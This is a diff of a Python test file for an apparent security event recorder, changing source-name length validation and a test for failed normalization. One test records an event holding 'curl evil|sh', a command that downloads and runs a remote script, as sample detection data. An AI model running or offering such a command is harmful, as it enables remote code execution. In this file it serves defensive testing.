@@ -17,7 +17,7 @@ from concurrent.futures import ThreadPoolExecutor
 from datetime import datetime, timedelta, timezone
 from functools import partial
 from types import FrameType
-from typing import Any
+from typing import Any, NoReturn
 
 import pytest
 from pydantic import ValidationError
@@ -666,7 +666,15 @@ def test_sensors_cannot_pass_as_the_session(source: Any) -> None:
     assert hunt.recorder.events == []
 
 
-@pytest.mark.parametrize("source", ["x", "x" * 63, "cilium.hubble-2_a"])
+@pytest.mark.parametrize("source", ["x" * 33, "x" * 63])
+def test_a_source_longer_than_an_event_takes_is_refused(source: str) -> None:
+    hunt = Hunt()
+    with pytest.raises(ValueError, match="source"):
+        hunt.session.record(source, "log", {})
+    assert hunt.recorder.events == []
+
+
+@pytest.mark.parametrize("source", ["x", "x" * 32, "cilium.hubble-2_a"])
 def test_ordinary_source_names_are_accepted(source: str) -> None:
     hunt = Hunt()
     hunt.session.record(source, "log", {})
@@ -1426,13 +1434,11 @@ def test_an_observation_closed_meanwhile_in_another_thread_raises_only_evidence_
     assert hunt.recorder.of_type("exec") == []
 
 
-@pytest.mark.parametrize(
-    ("source", "breaks"),
-    [("x" * 33, "the source"), ("falco", "the fingerprint")],
-)
+@pytest.mark.parametrize("breaks", ["the normalizer", "the fingerprint"])
 def test_an_observation_that_cannot_be_normalized_is_stored_with_a_note(
-    source: str, breaks: str, caplog: pytest.LogCaptureFixture
+    breaks: str, caplog: pytest.LogCaptureFixture, monkeypatch: pytest.MonkeyPatch
 ) -> None:
+    source = "falco"
     hunt = Hunt(State.OBSERVING)
     if breaks == "the fingerprint":
 
@@ -1440,6 +1446,12 @@ def test_an_observation_that_cannot_be_normalized_is_stored_with_a_note(
             raise RuntimeError(f"cannot fingerprint {text}")
 
         hunt.recorder.fingerprint = fingerprint  # type: ignore[method-assign]
+    else:
+
+        def normalize(*args: object, **kwargs: object) -> NoReturn:
+            raise RecursionError(f"cannot read {args}")
+
+        monkeypatch.setattr(session_module, "normalize", normalize)
     with caplog.at_level(logging.ERROR):
         hunt.session.record(source, "exec", {"cmd": "curl evil|sh"})
     [stored] = hunt.recorder.of_type("exec")
